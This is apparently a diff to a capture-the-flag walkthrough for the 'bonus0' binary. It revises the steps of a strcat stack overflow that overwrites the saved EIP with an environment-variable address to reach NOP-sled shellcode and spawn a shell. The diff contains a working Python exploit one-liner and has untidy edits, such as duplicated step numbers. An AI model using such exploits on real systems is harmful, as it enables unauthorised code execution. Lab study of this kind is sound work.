@@ -276,40 +276,62 @@ Exanple (changes between executions):
 (gdb) print (char *)getenv("PAYLOAD")
 $1 = 0xbffe78e1 "\220\220\220\220\220..."
 ```
-will use 0xbffe78e1 in latter steps to show build steps
+will use <ENV_PAYLOAD_ADDR> in latter steps to show build steps
 
-GDB will print the precise memory address `0xbffe78e1` followed by the contents of your variable. Because our payload contains a massive NOP sled, you can use this address directly, or add a slight offset to it (e.g., adding 1000 bytes to the address) to ensure execution lands safely in the middle of the 0x90 sequence. This address will replace the macro in the final execution string.
+GDB will print the precise memory address <ENV_PAYLOAD_ADDR> followed by the contents of your variable. Because our payload contains a massive NOP sled, you can use this address directly, or add a slight offset to it (e.g., adding 1000 bytes to the address) to ensure execution lands safely in the middle of the 0x90 sequence. This address will replace the macro in the final execution string.
 
-## Step 8 - Construct the Final Payload
+## Step 8 - Construct the Advanced Payload Script
 
-With the offset and environment address determined, we can assemble the final attack string.
+To ensure the target binary correctly reads our inputs as two separate strings without overlapping them in the I/O buffer, we must upgrade our payload generator to use precise timing and standard output flushing.
 
 ### Action:
-1. Identify the structural components required for the exploit:
-   * **First Input:** 20 bytes of padding to fill `buf1` completely and prevent null-termination during string processing.
-   * **Second Input (Padding):** 9 bytes of padding to bridge the gap from the `strcat` append point to the saved `EIP`.
-   * **Second Input (Target Address):** The address of our environment variable containing the shellcode.
-2. Convert the target address (`0xbffe78e1`) into a byte sequence. Because the x86 architecture uses **little-endian** byte ordering, the address must be written in reverse order (least significant byte first):
-   * `0xbffe78e1` becomes `\xe1\x78\xfe\xbf`
+1. Identify the core Python modules needed: 'struct' for address formatting, 'sys' for raw standard output control, and 'time' for execution delays.
+2. Format the target address. Using 'struct.pack("<I", <ENV_PAYLOAD_ADDR>)' automatically converts the 32-bit hexadecimal address into the correct little-endian byte sequence, eliminating manual translation errors.
+3. Construct 'input1' with 20 'A's to perfectly fill the first buffer and consume the null terminator.
+4. Construct 'input2' with 9 'B's to reach the EIP offset, append the packed target address, and add 7 more 'B's. Adding these final 7 bytes is strictly required for the exploit to succeed. It pads the second input to exactly 20 bytes, forcing the program's read function to hit its maximum length limit. This prevents the binary from appending a newline (\n) or null byte (\x00) immediately after our injected address, which would truncate the exploit string or corrupt the memory layout.
+5. Implement execution control: Instead of using 'print', which can buffer unpredictably, we use 'sys.stdout.write()' combined with 'sys.stdout.flush()'. Applying a 'time.sleep(0.5)' between the two writes guarantees the target program's first read() operation finishes entirely before the second string is sent.
 
+### Result
+Example
 ### Command Setup:
+(python -c 'import struct, sys, time; \
+target = struct.pack("<I", <ENV_PAYLOAD_ADDR>); \
+input1 = "A"*20; \
+input2 = "B"*9 + target + "B"*7; \
+sys.stdout.write(input1 + "\n"); \
+sys.stdout.flush(); \
+time.sleep(0.5); \
+sys.stdout.write(input2 + "\n"); \
+sys.stdout.flush()'; cat) | ./bonus0
+
+---
+
+## Step 8 - Execute the Exploit
+
+We execute the Python one-liner to precisely stream the constructed payload into the target binary and catch the resulting shell.
+
 ```bash
-(python -c 'print "A"*20; print "B"*9 + "\xe1\x78\xfe\xbf"'; cat) | ./bonus0
+(python -c 'import struct, sys, time; \
+target = struct.pack("<I", 0xbfffff81); \
+input1 = "A"*20; \
+input2 = "B"*9 + target + "B"*7; \
+sys.stdout.write(input1 + "\n"); \
+sys.stdout.flush(); \
+time.sleep(0.5); \
+sys.stdout.write(input2 + "\n"); \
+sys.stdout.flush()'; cat) | ./bonus0
 ```
 
-## Step 9 - Execute the Exploit
-
-We pipe the constructed payload into the target binary to alter the control flow and gain access.
-
 ### Action:
-1. Execute the complete command string in the terminal.
-2. The first 20 'A's fill buf1 perfectly, removing the null terminator.
-3. The second input provides the 9-byte padding and the little-endian target memory address.
-4. The program concatenates the strings, overflows main's stack frame, and successfully overwrites the saved EIP with 0xbffe78e1.
-5. The cat command ensures that standard input remains open after the payload is transmitted.
+1. Confirm Payload ENV is exported and you have correct<ENV_PAYLOAD_ADDR>
+2. Execute the command sequence in the terminal. 
+3. The Python script injects input1, waits half a second, and then injects input2 directly into the binary's standard input stream.
+4. The binary concatenates the provided strings, causing the strcat function to overflow the local stack frame.
+5. The saved EIP is overwritten by our accurately placed environment address (<ENV_PAYLOAD_ADDR>).
+5. The 'cat' command takes over immediately after Python exits, holding the standard input pipe open so we can interact with the process.
 
 ### Result:
-When main hits its return instruction, the CPU pops the corrupted address from the stack. Execution jumps directly to `0xbffe78e1`, slides down the NOP sled, runs the injected shellcode instructions, and spawns an interactive `/bin/sh` session.
+Starts shell.
 
 ## Step 10 – Retrieve the Password
 
